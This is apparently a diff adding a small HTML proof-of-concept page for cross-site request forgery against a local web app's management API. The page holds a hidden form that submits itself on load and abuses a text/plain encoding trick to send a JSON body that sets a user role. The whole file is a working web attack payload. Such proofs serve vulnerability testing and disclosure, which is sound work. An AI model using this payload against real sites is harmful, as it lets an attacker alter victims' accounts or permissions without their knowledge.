@@ -1,0 +1,10 @@
+<html>
+<body>
+<form id="CSRF_POC" action="http://localhost:3000/manage/app/api/" enctype="text/plain" method="POST">
+    <input type="hidden" name='{"role": "member"' value='"}'>
+</form>
+<script>
+  document.getElementById("CSRF_POC").submit();
+</script>
+ </body>
+</html>  
